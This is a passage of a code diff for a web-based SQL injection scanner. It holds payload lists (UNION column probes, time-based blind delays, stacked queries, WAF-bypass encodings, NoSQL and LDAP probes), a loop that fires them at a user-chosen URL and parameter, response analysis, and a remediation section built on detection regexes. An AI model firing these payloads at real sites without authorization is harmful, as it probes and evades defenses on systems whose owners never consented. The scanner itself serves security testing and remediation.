+                { name: "UNION NULL×3", payload: "' UNION SELECT NULL,NULL,NULL--", desc: "3-column probe", cat: "UNION", sev: "high" },
+                { name: "UNION NULL×4", payload: "' UNION SELECT NULL,NULL,NULL,NULL--", desc: "4-column probe", cat: "UNION", sev: "medium" },
+                { name: "UNION NULL×5", payload: "' UNION SELECT NULL,NULL,NULL,NULL,NULL--", desc: "5-column probe", cat: "UNION", sev: "medium" },
+                { name: "UNION ALL", payload: "' UNION ALL SELECT NULL--", desc: "UNION ALL variant", cat: "UNION", sev: "medium" },
+                { name: "ORDER BY 1", payload: "' ORDER BY 1--", desc: "Column count via ORDER BY", cat: "UNION", sev: "medium" },
+                { name: "ORDER BY 10", payload: "' ORDER BY 10--", desc: "High ORDER BY probe", cat: "UNION", sev: "medium" },
+                { name: "ORDER BY 50", payload: "' ORDER BY 50--", desc: "Very high ORDER BY", cat: "UNION", sev: "low" },
+            ],
+            timebased: [
+                { name: "MySQL SLEEP(5)", payload: "' AND SLEEP(5)--", desc: "MySQL time-based blind", cat: "Time", sev: "high" },
+                { name: "MySQL SLEEP IF", payload: "' AND IF(1=1,SLEEP(5),0)--", desc: "Conditional sleep", cat: "Time", sev: "high" },
+                { name: "MSSQL WAITFOR", payload: "'; WAITFOR DELAY '0:0:5'--", desc: "MSSQL time delay", cat: "Time", sev: "high" },
+                { name: "PgSQL pg_sleep", payload: "' AND pg_sleep(5)--", desc: "PostgreSQL sleep", cat: "Time", sev: "high" },
+                { name: "MySQL BENCHMARK", payload: "' AND BENCHMARK(5000000,SHA1('test'))--", desc: "CPU-based delay", cat: "Time", sev: "medium" },
+                { name: "SQLite randomblob", payload: "' AND 1=randomblob(500000000)--", desc: "SQLite delay", cat: "Time", sev: "medium" },
+            ],
+            waf_bypass: [
+                { name: "Case Toggle", payload: "' oR '1'='1", desc: "Mixed case bypass", cat: "WAF Bypass", sev: "medium" },
+                { name: "Double Encode", payload: "%2527%2520OR%25201%253D1--", desc: "Double URL encoding", cat: "WAF Bypass", sev: "medium" },
+                { name: "Comment Split", payload: "'/**/OR/**/1/**/=/**/1--", desc: "Comment-split keywords", cat: "WAF Bypass", sev: "medium" },
+                { name: "Tab Replace", payload: "'\tOR\t1=1--", desc: "Tab chars instead of spaces", cat: "WAF Bypass", sev: "low" },
+                { name: "Null Byte", payload: "%00' OR 1=1--", desc: "Null byte prefix", cat: "WAF Bypass", sev: "medium" },
+                { name: "URL Encode OR", payload: "' %4FR 1=1--", desc: "Partial URL encode", cat: "WAF Bypass", sev: "low" },
+                { name: "Concat Bypass", payload: "' OR 'a'='a' OR '", desc: "String concat bypass", cat: "WAF Bypass", sev: "medium" },
+                { name: "Double Dash Space", payload: "' OR 1=1 -- -", desc: "Extended comment", cat: "WAF Bypass", sev: "medium" },
+                { name: "Hex Encode", payload: "' OR 0x31=0x31--", desc: "Hex-encoded values", cat: "WAF Bypass", sev: "medium" },
+                { name: "Char Function", payload: "' OR CHAR(49)=CHAR(49)--", desc: "CHAR() function bypass", cat: "WAF Bypass", sev: "medium" },
+            ],
+            encoded: [
+                { name: "URL Single Quote", payload: "%27", desc: "URL-encoded single quote", cat: "Encoded", sev: "medium" },
+                { name: "URL OR Inject", payload: "%27%20OR%20%271%27%3D%271", desc: "Full URL-encoded OR", cat: "Encoded", sev: "medium" },
+                { name: "Unicode Quote", payload: "\u0027", desc: "Unicode single quote", cat: "Encoded", sev: "low" },
+                { name: "HTML Entity", payload: "&#39; OR 1=1--", desc: "HTML entity quote", cat: "Encoded", sev: "low" },
+                { name: "Hex Quote", payload: "0x27", desc: "Hex-encoded quote", cat: "Encoded", sev: "low" },
+            ],
+            stacked: [
+                { name: "Stacked Select", payload: "'; SELECT 1--", desc: "Stacked query probe", cat: "Stacked", sev: "high" },
+                { name: "Stacked Sleep", payload: "'; SELECT SLEEP(5)--", desc: "Stacked with sleep", cat: "Stacked", sev: "high" },
+                { name: "Multi-Statement", payload: "'; SELECT 1; SELECT 2--", desc: "Multiple statements", cat: "Stacked", sev: "medium" },
+            ],
+            special: [
+                { name: "JSON Break", payload: '{"$gt":""}', desc: "NoSQL injection probe", cat: "Special", sev: "medium" },
+                { name: "LDAP Probe", payload: "*)(&", desc: "LDAP injection check", cat: "Special", sev: "low" },
+                { name: "XPath Probe", payload: "' or 1=1 or ''='", desc: "XPath injection", cat: "Special", sev: "low" },
+                { name: "Wildcard", payload: "%", desc: "SQL wildcard", cat: "Special", sev: "low" },
+                { name: "Semicolon", payload: ";", desc: "Statement terminator", cat: "Special", sev: "low" },
+            ],
+        };
+
+        const SQL_ERROR_KW = [
+            "you have an error in your sql syntax", "warning: mysql", "unclosed quotation mark",
+            "mysql_fetch", "mysql_num_rows", "mysql_query", "postgresql", "pg_query", "pg_exec",
+            "unterminated quoted string", "microsoft ole db provider", "mssql_query",
+            "[microsoft][odbc sql server driver]", "ora-00933", "ora-01756", "ora-", "oracle error",
+            "sqlite3.operationalerror", "sqlite_error", "sql syntax", "sql error", "syntax error",
+            "unexpected end of sql", "invalid query", "odbc drivers error",
+            "quoted string not properly terminated", "division by zero", "sqlexception",
+            "psqlexception", "mariadb", "incorrect syntax near", "unrecognized token",
+        ];
+
+        // ═══════════════════
+        // STATE
+        // ═══════════════════
+        let scanning = false, abortCtrl = null, baseline = { status: null, length: null, time: null, body: '' };
+        let scanMode = 'quick', allResults = [], customPayloads = [], detectedWAFs = [], detectedDB = null;
+
+        function getPayloads() {
+            const tb = document.getElementById('timeBased').checked;
+            const waf = document.getElementById('wafBypass').checked;
+            const enc = document.getElementById('encodedPayloads').checked;
+            if (scanMode === 'custom') return customPayloads;
+            let p = [...PAYLOADS.basic];
+            if (scanMode === 'quick') { p.push(...PAYLOADS.boolean.slice(0, 4), ...PAYLOADS.comment.slice(0, 3), ...PAYLOADS.error.slice(0, 2), ...PAYLOADS.union.slice(0, 1)) }
+            else if (scanMode === 'standard') { p.push(...PAYLOADS.boolean, ...PAYLOADS.comment, ...PAYLOADS.error, ...PAYLOADS.union.slice(0, 5), ...PAYLOADS.stacked.slice(0, 1)) }
+            else if (scanMode === 'deep') { p.push(...PAYLOADS.boolean, ...PAYLOADS.comment, ...PAYLOADS.error, ...PAYLOADS.union, ...PAYLOADS.stacked, ...PAYLOADS.special) }
+            if (tb) p.push(...PAYLOADS.timebased);
+            if (waf) p.push(...PAYLOADS.waf_bypass);
+            if (enc) p.push(...PAYLOADS.encoded);
+            return p;
+        }
+
+        // ═══════════════════
+        // HELPERS
+        // ═══════════════════
+        function log(msg, level = 'info') { const a = document.getElementById('logArea'); a.classList.add('visible'); const d = document.createElement('div'); d.className = `log-line log-${level}`; d.textContent = `[${new Date().toLocaleTimeString()}] ${msg}`; a.appendChild(d); a.scrollTop = a.scrollHeight }
+        function esc(s) { const d = document.createElement('div'); d.textContent = s; return d.innerHTML }
+        function setMode(m) { scanMode = m; document.querySelectorAll('.mode-pill').forEach(p => p.classList.toggle('active', p.dataset.mode === m)) }
+        function showCustomModal() { document.getElementById('customModal').classList.add('visible') }
+        function closeCustomModal() { document.getElementById('customModal').classList.remove('visible') }
+        function saveCustomPayloads() {
+            const text = document.getElementById('customPayloadText').value;
+            customPayloads = text.split('\n').filter(l => l.trim() && !l.trim().startsWith('#')).map((l, i) => ({ name: `Custom #${i + 1}`, payload: l.trim(), desc: 'User-defined payload', cat: 'Custom', sev: 'medium' }));
+            closeCustomModal();
+            document.querySelector('[data-mode="custom"] .mode-count').textContent = `${customPayloads.length} payloads`;
+        }
+
+        async function autoDetectParams() {
+            const url = document.getElementById('targetUrl').value.trim();
+            if (!url) { alert('Enter a URL first'); return }
+            try {
+                const r = await fetch('/api/detect-params', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ url }) });
+                const d = await r.json();
+                if (d.params && d.params.length > 0) { document.getElementById('paramName').value = d.params[0]; alert(`Found params: ${d.params.join(', ')}\nFirst param "${d.params[0]}" auto-filled.`) }
+                else alert('No URL parameters found. Try adding ?param=value to the URL.');
+            } catch (e) { alert('Error: ' + e.message) }
+        }
+
+        function checkSQLErrors(body) { const l = (body || '').toLowerCase(); return SQL_ERROR_KW.filter(k => l.includes(k)) }
+
+        function getSeverityClass(sev) { return { critical: 'sev-critical', high: 'sev-high', medium: 'sev-medium', low: 'sev-low', info: 'sev-info' }[sev] || 'sev-info' }
+
+        async function sendPayload(url, param, method, ct, cookies, headers, payload) {
+            const r = await fetch('/api/test', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ url, param, method, content_type: ct, cookies, headers, payload }), signal: abortCtrl?.signal });
+            return await r.json();
+        }
+
+        function analyze(pi, resp) {
+            const r = {
+                name: pi.name, payload: pi.payload, desc: pi.desc, cat: pi.cat, sev: pi.sev, verdict: 'LIKELY SAFE', confidence: 'low', indicators: [],
+                status: resp.status_code, length: resp.response_length, time: resp.response_time,
+                bodySnippet: resp.body_snippet || '', responseHeaders: resp.response_headers || {}, testedUrl: resp.tested_url || '',
+                sqlErrors: [], dbFingerprint: resp.db_fingerprint || null, wafDetected: resp.waf_detected || [], reflected: resp.payload_reflected || false,
+                sqlErrorsDetail: resp.sql_errors_detail || []
+            };
+
+            if (resp.error && resp.error.toLowerCase().includes('timeout')) { r.indicators.push('⏱ Timed out (possible blind SQLi)'); r.verdict = 'POSSIBLE VULN'; r.confidence = 'medium'; r.sev = 'critical'; return r }
+            if (resp.error) { r.indicators.push(`❌ ${resp.error}`); r.verdict = 'INCONCLUSIVE'; return r }
+
+            // SQL errors
+            const errs = checkSQLErrors(resp.body_snippet);
+            if (errs.length > 0) { r.indicators.push(`🔴 SQL errors: ${errs.slice(0, 3).join(', ')}`); r.verdict = 'POSSIBLE VULN'; r.confidence = 'high'; r.sqlErrors = errs; r.sev = 'critical' }
+
+            // DB fingerprint
+            if (r.dbFingerprint) { r.indicators.push(`🗄️ Database: ${r.dbFingerprint}`); if (!detectedDB) { detectedDB = r.dbFingerprint; document.getElementById('dbAlert').classList.add('visible'); document.getElementById('dbText').textContent = `Database fingerprinted: ${r.dbFingerprint}` } }
+
+            // WAF
+            if (r.wafDetected.length > 0) { const newW = r.wafDetected.filter(w => !detectedWAFs.includes(w)); if (newW.length > 0) { detectedWAFs.push(...newW); r.indicators.push(`🛡️ WAF: ${newW.join(', ')}`); document.getElementById('wafAlert').classList.add('visible'); document.getElementById('wafText').textContent = `WAF detected: ${detectedWAFs.join(', ')}` } }
+
+            // Status anomaly
+            if (resp.status_code >= 500 && baseline.status < 500) { r.indicators.push(`🟠 HTTP ${resp.status_code} (baseline ${baseline.status})`); if (r.verdict !== 'POSSIBLE VULN') { r.verdict = 'POSSIBLE VULN'; r.confidence = 'medium'; r.sev = 'high' } }
+
+            // Length delta
+            if (baseline.length != null && resp.response_length != null) {
+                const d = Math.abs(resp.response_length - baseline.length), ratio = d / Math.max(baseline.length, 1);
+                if (ratio > .3) { r.indicators.push(`🟡 Length Δ${d} (${(ratio * 100).toFixed(0)}%)`); if (r.verdict === 'LIKELY SAFE') r.verdict = 'INCONCLUSIVE' }
+            }
+
+            // Time delta
+            if (baseline.time != null && resp.response_time != null) {
+                const td = resp.response_time - baseline.time;
+                if (td > 4) { r.indicators.push(`🔴 Delay ${resp.response_time}s (Δ${td.toFixed(1)}s)`); r.verdict = 'POSSIBLE VULN'; r.confidence = 'high'; r.sev = 'critical' }
+            }
+
+            // Reflection
+            if (r.reflected) { r.indicators.push('🪞 Payload reflected in response'); if (r.verdict === 'LIKELY SAFE') r.verdict = 'INCONCLUSIVE' }
+
+            // Response similarity
+            if (baseline.body && resp.body_snippet) {
+                const sim = similarity(baseline.body, resp.body_snippet);
+                if (sim < 0.5 && r.verdict === 'LIKELY SAFE') { r.indicators.push(`📊 Low similarity: ${(sim * 100).toFixed(0)}%`); r.verdict = 'INCONCLUSIVE' }
+            }
+
+            if (!r.indicators.length) r.indicators.push('✅ No anomalies');
+            return r;
+        }
+
+        function similarity(a, b) { if (!a || !b) return 1; const s = a.length < 500 ? a : a.slice(0, 500), t = b.length < 500 ? b : b.slice(0, 500); let m = 0; const short = s.length < t.length ? s : t, long = s.length < t.length ? t : s; for (let i = 0; i < short.length; i++)if (long.includes(short[i])) m++; return m / Math.max(long.length, 1) }
+
+        // ═══════════════════
+        // RENDERING
+        // ═══════════════════
+        function renderResult(r) {
+            const list = document.getElementById('resultsList');
+            const cls = r.verdict === 'POSSIBLE VULN' ? 'vuln' : r.verdict === 'INCONCLUSIVE' ? 'inconclusive' : 'safe';
+            const bc = r.verdict === 'POSSIBLE VULN' ? 'badge-vuln' : r.verdict === 'INCONCLUSIVE' ? 'badge-inc' : 'badge-safe';
+            const did = 'd-' + Date.now() + '-' + Math.random().toString(36).substr(2, 5);
+            const ao = r.verdict !== 'LIKELY SAFE';
+            let hh = ''; if (r.responseHeaders && Object.keys(r.responseHeaders).length) hh = Object.entries(r.responseHeaders).map(([k, v]) => `<div><span class="hn">${esc(k)}:</span> ${esc(v)}</div>`).join('');
+            let bh = esc(r.bodySnippet || 'No body');
+            if (r.sqlErrors.length) for (const kw of r.sqlErrors) { const rx = new RegExp('(' + kw.replace(/[.*+?^${}()|[\]\\]/g, '\\$&') + ')', 'gi'); bh = bh.replace(rx, '<span class="sql-hl">$1</span>') }
+
+            const div = document.createElement('div'); div.className = `result-item ${cls}`; div.dataset.verdict = cls;
+            div.innerHTML = `<div class="result-header"><span class="result-name">${r.name} <span class="tag tag-${r.cat === 'WAF Bypass' ? 'orange' : r.cat === 'Time' ? 'purple' : r.cat === 'UNION' ? 'cyan' : 'green'}">${r.cat}</span> <span class="severity ${getSeverityClass(r.sev)}">${r.sev.toUpperCase()}</span></span><span class="result-badge ${bc}">${r.verdict}</span></div>
+<div class="result-payload">${esc(r.payload)}</div><div class="result-desc">${r.desc}</div>
+<div class="result-meta"><span>📡 HTTP ${r.status || '?'}</span><span>📏 ${r.length || '?'} chars</span><span>⏱ ${r.time || '?'}s</span><span>🎯 ${r.confidence}</span>${r.dbFingerprint ? `<span>🗄️ ${r.dbFingerprint}</span>` : ''}</div>
+<div class="result-indicators">${r.indicators.map(i => `<div>${i}</div>`).join('')}</div>
+<button class="detail-toggle" onclick="toggleD('${did}',this)">${ao ? '▼ Hide' : '▶ Show'} Details</button>
+<div class="detail-section ${ao ? 'open' : ''}" id="${did}">
+${r.testedUrl ? `<div class="detail-label">🔗 URL</div><div class="detail-url">${esc(r.testedUrl)}</div>` : ''}
+<div class="detail-label">📄 Response Body (${r.bodySnippet ? r.bodySnippet.length : 0} chars)</div><div class="detail-body">${bh}</div>
+${hh ? `<div class="detail-label">📋 Headers</div><div class="detail-headers">${hh}</div>` : ''}
+${r.sqlErrors.length ? `<div class="detail-label">🔍 SQL Keywords</div><div style="display:flex;flex-wrap:wrap;gap:4px;margin-top:3px">${r.sqlErrors.map(k => `<span class="tag tag-red">${esc(k)}</span>`).join('')}</div>` : ''}
+${r.sqlErrorsDetail.length ? `<div class="detail-label">🗄️ DB Attribution</div><div style="display:flex;flex-wrap:wrap;gap:4px;margin-top:3px">${r.sqlErrorsDetail.map(e => `<span class="tag tag-purple">${esc(e.db)}: ${esc(e.keyword)}</span>`).join('')}</div>` : ''}
+${r.reflected ? '<div class="detail-label">🪞 Payload Reflection</div><div style="font-size:11px;color:var(--orange)">The injected payload was found in the response body — possible reflection point.</div>' : ''}
+</div>`;
+            list.appendChild(div); div.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
+        }
+        function toggleD(id, btn) { const el = document.getElementById(id); const o = el.classList.toggle('open'); btn.textContent = o ? '▼ Hide Details' : '▶ Show Details' }
+
+        function renderSummary(results) {
+            const v = results.filter(r => r.verdict === 'POSSIBLE VULN').length;
+            const i = results.filter(r => r.verdict === 'INCONCLUSIVE').length;
+            const s = results.filter(r => r.verdict === 'LIKELY SAFE').length;
+            document.getElementById('statVuln').textContent = v; document.getElementById('statInc').textContent = i;
+            document.getElementById('statSafe').textContent = s; document.getElementById('statTotal').textContent = results.length;
+            let t = v > 0 ? '⚠️ <strong>Possible vulnerabilities detected.</strong> Verify manually. Do NOT exploit.' : i > 0 ? '🟡 Some inconclusive results. Manual review recommended.' : '🟢 No SQL injection indicators found.';
+            if (detectedDB) t += ` <strong>Database: ${detectedDB}</strong>`;
+            if (detectedWAFs.length) t += ` | WAF: ${detectedWAFs.join(', ')}`;
+            document.getElementById('summaryText').innerHTML = t; document.getElementById('summaryCard').style.display = 'block'; document.getElementById('toolbar').style.display = 'flex';
+        }
+
+        function filterResults(type) { document.querySelectorAll('.result-item').forEach(el => { el.style.display = (type === 'all' || el.dataset.verdict === type) ? 'block' : 'none' }) }
+        function exportJSON() { const blob = new Blob([JSON.stringify({ scan: { mode: scanMode, timestamp: new Date().toISOString(), target: document.getElementById('targetUrl').value, param: document.getElementById('paramName').value, db: detectedDB, wafs: detectedWAFs }, results: allResults }, null, 2)], { type: 'application/json' }); const a = document.createElement('a'); a.href = URL.createObjectURL(blob); a.download = `sqli-scan-${Date.now()}.json`; a.click() }
+
+        // ═══════════════════
+        // MAIN SCAN
+        // ═══════════════════
+        async function startScan() {
+            if (scanning) { scanning = false; abortCtrl?.abort(); return }
+            const url = document.getElementById('targetUrl').value.trim();
+            const param = document.getElementById('paramName').value.trim();
+            if (!url) { alert('Enter a URL'); return } if (!param) { alert('Enter a parameter'); return }
+            const method = document.getElementById('httpMethod').value;
+            const ct = document.getElementById('contentType').value;
+            const delay = parseFloat(document.getElementById('delay').value) || 1;
+            const cookies = document.getElementById('cookies').value.trim();
+            const headers = document.getElementById('customHeaders').value.trim();
+            const payloads = getPayloads();
+            if (!payloads.length) { alert('No payloads selected'); return }
+
+            scanning = true; abortCtrl = new AbortController(); allResults = []; detectedWAFs = []; detectedDB = null;
+            document.getElementById('resultsList').innerHTML = ''; document.getElementById('summaryCard').style.display = 'none';
+            document.getElementById('toolbar').style.display = 'none'; document.getElementById('logArea').innerHTML = '';
+            document.getElementById('logArea').classList.add('visible'); document.getElementById('resultsContainer').classList.add('visible');
+            document.getElementById('progressContainer').classList.add('visible');
+            document.getElementById('wafAlert').classList.remove('visible'); document.getElementById('dbAlert').classList.remove('visible');
+            const btn = document.getElementById('startBtn'); btn.textContent = '⏹ Stop Scan'; btn.className = 'btn btn-stop';
+
+            log(`Advanced scan starting — ${scanMode} mode, ${payloads.length} payloads`, 'info');
+            log(`Target: ${url} | Param: ${param} | Method: ${method}`, 'info');
+            log('Establishing baseline...', 'info');
+
+            try {
+                const br = await sendPayload(url, param, method, ct, cookies, headers, 'test123');
+                if (br.error) { log('Baseline failed: ' + br.error, 'error'); resetUI(); return }
+                baseline = { status: br.status_code, length: br.response_length, time: br.response_time, body: br.body_snippet || '' };
+                log(`Baseline: HTTP ${baseline.status} | ${baseline.length} chars | ${baseline.time}s`, 'success');
+                if (br.waf_detected?.length) { detectedWAFs = br.waf_detected; log(`⚠️ WAF detected: ${detectedWAFs.join(', ')}`, 'warn'); document.getElementById('wafAlert').classList.add('visible'); document.getElementById('wafText').textContent = `WAF detected: ${detectedWAFs.join(', ')}` }
+            } catch (e) { if (e.name === 'AbortError') { log('Aborted', 'warn') } else log('Error: ' + e.message, 'error'); resetUI(); return }
+
+            for (let i = 0; i < payloads.length; i++) {
+                if (!scanning) break;
+                const p = payloads[i]; const pct = ((i + 1) / payloads.length * 100).toFixed(0);
+                document.getElementById('progressBar').style.width = pct + '%';
+                document.getElementById('progressLabel').textContent = `[${p.cat}] ${p.name}`;
+                document.getElementById('progressCount').textContent = `${i + 1}/${payloads.length}`;
+                log(`[${i + 1}/${payloads.length}] ${p.cat}/${p.name}: ${p.payload}`, 'info');
+
+                try {
+                    const resp = await sendPayload(url, param, method, ct, cookies, headers, p.payload);
+                    const a = analyze(p, resp); allResults.push(a); renderResult(a);
+                    const ic = a.verdict === 'POSSIBLE VULN' ? '🔴' : a.verdict === 'INCONCLUSIVE' ? '🟡' : '🟢';
+                    log(`  → ${ic} ${a.verdict} (${a.confidence})` + (a.dbFingerprint ? ` [${a.dbFingerprint}]` : ''), a.verdict === 'POSSIBLE VULN' ? 'error' : a.verdict === 'INCONCLUSIVE' ? 'warn' : 'success');
+                } catch (e) { if (e.name === 'AbortError') { log('Aborted', 'warn'); break } log('  → Error: ' + e.message, 'error') }
+                if (i < payloads.length - 1 && scanning) await new Promise(r => setTimeout(r, delay * 1000));
+            }
+            if (allResults.length) renderSummary(allResults);
+            // Show code fixer if vulns found
+            const vulnCount = allResults.filter(r => r.verdict === 'POSSIBLE VULN').length;
+            if (vulnCount > 0) {
+                document.getElementById('fixerContainer').classList.add('visible');
+                log(`⚠️ ${vulnCount} possible vulnerabilities found — Code Fixer section enabled below.`, 'warn');
+            }
+            log(`Scan complete. ${allResults.length} payloads tested.`, 'success'); resetUI();
+        }
+
+        function resetUI() { scanning = false; const btn = document.getElementById('startBtn'); btn.textContent = '🚀 Start Advanced Scan'; btn.className = 'btn btn-primary'; document.getElementById('progressLabel').classList.remove('pulsing') }
+
+        // ═══════════════════════════════════════
+        // CODE FIXER ENGINE
+        // ═══════════════════════════════════════
+        let selectedLang = 'php';
+        function setLang(lang) {
+            selectedLang = lang;
+            document.querySelectorAll('.lang-pill').forEach(p => p.classList.toggle('active', p.dataset.lang === lang));
+        }
+
+        const VULN_PATTERNS = {
+            php: [
+                {
+                    regex: /\$\w+\s*=\s*["']SELECT\b[^"']*["']\s*\.\s*\$_(GET|POST|REQUEST|COOKIE)\[/gi,
+                    name: 'String concatenation with user input in SQL query',
+                    fix: (m) => `// Use prepared statements instead:\n$stmt = $conn->prepare("SELECT ... WHERE col = ?");\n$stmt->bind_param("s", $userInput);\n$stmt->execute();\n$result = $stmt->get_result();`,
+                    explanation: 'Never concatenate user input directly into SQL queries. Use prepared statements with parameterized queries (? placeholders).'
+                },
+                {
+                    regex: /mysqli?_query\s*\(\s*\$\w+\s*,\s*["'][^"']*["']\s*\.\s*\$/gi,
+                    name: 'Direct query with concatenated variable',
+                    fix: (m) => `// Use prepared statements:\n$stmt = $conn->prepare("SELECT * FROM table WHERE col = ?");\n$stmt->bind_param("s", $variable);\n$stmt->execute();`,
+                    explanation: 'Replace mysqli_query() with concatenated strings with prepare() + bind_param() + execute().'
+                },
+                {
+                    regex: /\$\w+\s*=\s*["'].*?(INSERT|UPDATE|DELETE)\b[^"']*["']\s*\.\s*\$/gi,
+                    name: 'INSERT/UPDATE/DELETE with string concatenation',
+                    fix: (m) => `// Use prepared statements for write operations too:\n$stmt = $conn->prepare("INSERT INTO table (col) VALUES (?)");\n$stmt->bind_param("s", $value);\n$stmt->execute();`,
+                    explanation: 'Write operations (INSERT, UPDATE, DELETE) are equally vulnerable to SQLi. Always use prepared statements.'
+                },
+                {
+                    regex: /mysql_real_escape_string|addslashes/gi,
+                    name: 'Using escape functions instead of prepared statements',
+                    fix: (m) => `// Don't rely on escaping — use prepared statements:\n$stmt = $pdo->prepare("SELECT * FROM users WHERE name = :name");\n$stmt->execute(['name' => $name]);`,
+                    explanation: 'Escape functions can be bypassed in many cases. Prepared statements are the only reliable defense.'
+                },
+            ],
+            python: [
+                {
+                    regex: /execute\s*\(\s*["'].*?%s.*?["']\s*%/gi,
+                    name: 'String formatting with % in SQL query',
+                    fix: (m) => `# Use parameterized queries:\ncursor.execute("SELECT * FROM users WHERE id = %s", (user_id,))`,
+                    explanation: 'Pass parameters as a tuple in the second argument of execute(), never use % string formatting.'
+                },
+                {
+                    regex: /execute\s*\(\s*f["']|execute\s*\(\s*["'].*?\{/gi,
+                    name: 'f-string or .format() in SQL query',
+                    fix: (m) => `# Use parameterized queries (pass params as tuple):\ncursor.execute("SELECT * FROM users WHERE name = %s", (name,))\n# Or with named params:\ncursor.execute("SELECT * FROM users WHERE name = :name", {"name": name})`,
+                    explanation: 'Never use f-strings or .format() to build SQL queries. Pass parameters separately.'
+                },
+                {
+                    regex: /execute\s*\(\s*["'].*?["']\s*\+/gi,
+                    name: 'String concatenation in SQL query',
+                    fix: (m) => `# Use parameterized queries:\ncursor.execute("SELECT * FROM table WHERE col = ?", (value,))`,
+                    explanation: 'String concatenation with + is just as dangerous as other interpolation methods.'
+                },
+            ],
+            node: [
+                {
+                    regex: /query\s*\(\s*[`"'].*?\$\{/gi,
+                    name: 'Template literal in SQL query',
+                    fix: (m) => `// Use parameterized queries:\ndb.query("SELECT * FROM users WHERE id = ?", [userId], callback);\n// Or with a promise-based driver:\nconst [rows] = await pool.execute("SELECT * FROM users WHERE id = ?", [userId]);`,
+                    explanation: 'Never use template literals (`${...}`) in SQL strings. Use ? placeholders and pass values as an array.'
+                },
+                {
+                    regex: /query\s*\(\s*["'].*?["']\s*\+/gi,
+                    name: 'String concatenation in SQL query',
+                    fix: (m) => `// Use parameterized queries:\ndb.query("SELECT * FROM users WHERE id = ?", [userId]);`,
+                    explanation: 'String concatenation in SQL queries is vulnerable. Use ? placeholders.'
+                },
+                {
+                    regex: /\$\{.*?req\.(body|params|query)/gi,
+                    name: 'Direct request input in template literal',
+                    fix: (m) => `// Sanitize + parameterize:\nconst id = parseInt(req.params.id); // validate type\ndb.query("SELECT * FROM users WHERE id = ?", [id]);`,
+                    explanation: 'Always validate and parameterize request inputs before using them in queries.'
+                },
+            ],
+            java: [
+                {
+                    regex: /Statement.*?execute(Query|Update)\s*\(\s*["'].*?["']\s*\+/gi,
+                    name: 'Statement with string concatenation',
+                    fix: (m) => `// Use PreparedStatement:\nPreparedStatement ps = conn.prepareStatement("SELECT * FROM users WHERE id = ?");\nps.setInt(1, userId);\nResultSet rs = ps.executeQuery();`,
+                    explanation: 'Never use Statement with concatenation. Use PreparedStatement with setXxx() methods.'
+                },
+                {
+                    regex: /createStatement|executeQuery\s*\(\s*["'].*?\+/gi,
+                    name: 'createStatement with dynamic SQL',
+                    fix: (m) => `// Use PreparedStatement instead of createStatement:\nPreparedStatement ps = conn.prepareStatement("SELECT * FROM table WHERE col = ?");\nps.setString(1, value);`,
+                    explanation: 'createStatement() should never be used with dynamic SQL. Always use prepareStatement().'
+                },
+            ],
+            csharp: [
+                {
+                    regex: /SqlCommand.*?["'].*?["']\s*\+|new SqlCommand\s*\(\s*\$"/gi,
+                    name: 'SqlCommand with concatenation or interpolation',
+                    fix: (m) => `// Use SqlParameter:\nvar cmd = new SqlCommand("SELECT * FROM users WHERE id = @id", conn);\ncmd.Parameters.AddWithValue("@id", userId);\nvar reader = cmd.ExecuteReader();`,
+                    explanation: 'Use @paramName placeholders and AddWithValue() or Add() to pass parameters safely.'
+                },
+                {
+                    regex: /ExecuteReader|ExecuteNonQuery|ExecuteScalar/gi,
+                    name: 'Verify all Execute calls use parameters',
+                    fix: (m) => `// Ensure all commands use parameters:\nusing var cmd = new SqlCommand("SELECT * FROM table WHERE col = @val", conn);\ncmd.Parameters.Add(new SqlParameter("@val", SqlDbType.NVarChar) { Value = input });`,
+                    explanation: 'Every Execute call should use a parameterized command. Review each one.'
+                },
+            ],
+            ruby: [
+                {
+                    regex: /where\s*\(\s*["'].*?#\{/gi,
+                    name: 'String interpolation in ActiveRecord where',
+                    fix: (m) => `# Use parameterized conditions:\nUser.where("name = ?", params[:name])\n# Or safer hash syntax:\nUser.where(name: params[:name])`,
+                    explanation: 'Use ? placeholders or hash conditions in ActiveRecord. Never interpolate into where strings.'
+                },
+                {
+                    regex: /execute\s*\(\s*["'].*?#\{/gi,
+                    name: 'Raw SQL with string interpolation',
+                    fix: (m) => `# Use sanitize_sql or parameterized queries:\nActiveRecord::Base.connection.exec_query("SELECT * FROM users WHERE id = $1", "SQL", [[nil, id]])`,
+                    explanation: 'For raw SQL in Rails, use exec_query with bind parameters.'
+                },
+            ],
+            go: [
+                {
+                    regex: /fmt\.Sprintf.*?(SELECT|INSERT|UPDATE|DELETE)/gi,
+                    name: 'fmt.Sprintf used to build SQL query',
+                    fix: (m) => `// Use parameterized queries:\nrows, err := db.Query("SELECT * FROM users WHERE id = $1", userID)\n// Or for exec:\n_, err := db.Exec("INSERT INTO users (name) VALUES ($1)", name)`,
+                    explanation: 'Never use fmt.Sprintf for SQL. Use $1, $2 placeholders (PostgreSQL) or ? (MySQL) with db.Query/db.Exec.'
+                },
+                {
+                    regex: /".*?(SELECT|INSERT|UPDATE|DELETE).*?"\s*\+/gi,
+                    name: 'String concatenation in SQL',
+                    fix: (m) => `// Use parameterized queries:\ndb.QueryRow("SELECT * FROM users WHERE name = ?", name)`,
+                    explanation: 'Pass parameters as additional arguments to Query/Exec functions.'
+                },
+            ],
+        };
+
+        function analyzeCode() {
+            const code = document.getElementById('codeInput').value;
+            const output = document.getElementById('fixOutput');
+            if (!code.trim()) { alert('Paste your code first'); return; }
+
+            const patterns = VULN_PATTERNS[selectedLang] || [];
+            const findings = [];
+
+            for (const pat of patterns) {
+                const regex = new RegExp(pat.regex.source, pat.regex.flags);
+                let match;
+                while ((match = regex.exec(code)) !== null) {
+                    findings.push({
+                        pattern: pat.name,
+                        matched: match[0],
+                        index: match.index,
+                        fix: pat.fix(match[0]),
+                        explanation: pat.explanation,
+                    });
+                }
+            }
+
+            // Also check for generic dangerous patterns
+            const genericPatterns = [
+                { regex: /eval\s*\(/gi, name: 'eval() detected — potential code injection risk', explanation: 'eval() can execute arbitrary code. Remove it if possible.' },
+                { regex: /innerHTML\s*=/gi, name: 'innerHTML assignment — potential XSS', explanation: 'Use textContent instead of innerHTML to prevent XSS.' },
+            ];
+            for (const gp of genericPatterns) {
+                const regex = new RegExp(gp.regex.source, gp.regex.flags);
+                let match;
+                while ((match = regex.exec(code)) !== null) {
+                    findings.push({ pattern: gp.name, matched: match[0], index: match.index, fix: gp.explanation, explanation: gp.explanation });
+                }
+            }
+
+            if (findings.length === 0) {
